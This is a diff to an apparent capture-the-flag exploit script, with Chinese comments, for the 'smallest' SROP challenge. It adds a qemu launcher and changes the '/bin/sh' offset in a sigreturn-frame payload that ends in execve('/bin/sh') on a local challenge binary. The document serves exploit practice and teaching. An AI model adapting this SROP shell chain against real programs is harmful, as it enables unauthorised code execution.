@@ -20,6 +20,7 @@ read(0, rsp, 0x400) + ret。能做的只有两件事：
 于是攻击分三段：先泄漏栈地址，再用 SIGRETURN 完成一次 read 并拿到栈上
 控制权，最后用第二个 sigcontext 把 rax/rdi/rsi/rdx/rip 设成 execve("/bin/sh")。
 """
+import platform
 import sys
 from pathlib import Path
 
@@ -31,6 +32,17 @@ from pwn import (SigreturnFrame, constants, context, flat, log, p64, sleep,
 from common import load, launch, prove
 
 BIN = "challenges/srop/smallest/smallest"
+
+
+def launcher() -> list[str]:
+    """原生 x86_64 直接跑；aarch64 宿主机上用 qemu-x86_64（Rosetta 不支持 rt_sigreturn）。"""
+    target = str(Path(__file__).resolve().parents[1] / BIN)
+    if platform.machine() in ("x86_64", "amd64"):
+        return [target]
+    return ["qemu-x86_64", target]
+
+
+SH_OFF = 0x200          # "/bin/sh" 放在 frame 之后，避免被 304 字节的 sigcontext 覆盖
 START = 0x4000B0        # xor rax,rax; mov edx,0x400; ...; syscall; ret
 SYSCALL_RET = 0x4000BE  # 只执行 syscall; ret
 
@@ -50,7 +62,7 @@ def main() -> int:
     elf = load(BIN)
     log.info("代码段只有 %d 字节：ok", elf.get_section_by_name(".text")["sh_size"])
 
-    sh = launch(BIN)
+    sh = launch(BIN, argv=launcher())
     stack_addr = leak_stack(sh)
     log.success("栈地址 = %#x", stack_addr)
 
@@ -74,14 +86,14 @@ def main() -> int:
     # 第 3 段：第二个 sigcontext —— execve("/bin/sh", 0, 0)
     frame2 = SigreturnFrame()
     frame2.rax = constants.SYS_execve
-    frame2.rdi = stack_addr + 0x120      # "/bin/sh" 落在 0x120 处
+    frame2.rdi = stack_addr + SH_OFF      # "/bin/sh" 落在 frame 之后
     frame2.rsi = 0
     frame2.rdx = 0
     frame2.rsp = stack_addr
     frame2.rip = SYSCALL_RET
 
     payload = p64(START) + b"b" * 8 + bytes(frame2)
-    payload = payload.ljust(0x120, b"\x00") + b"/bin/sh\x00"
+    payload = payload.ljust(SH_OFF, b"\x00") + b"/bin/sh\x00"
     sh.send(payload)
     sleep(0.3)
     sh.send(p64(SYSCALL_RET) + b"b" * 7)
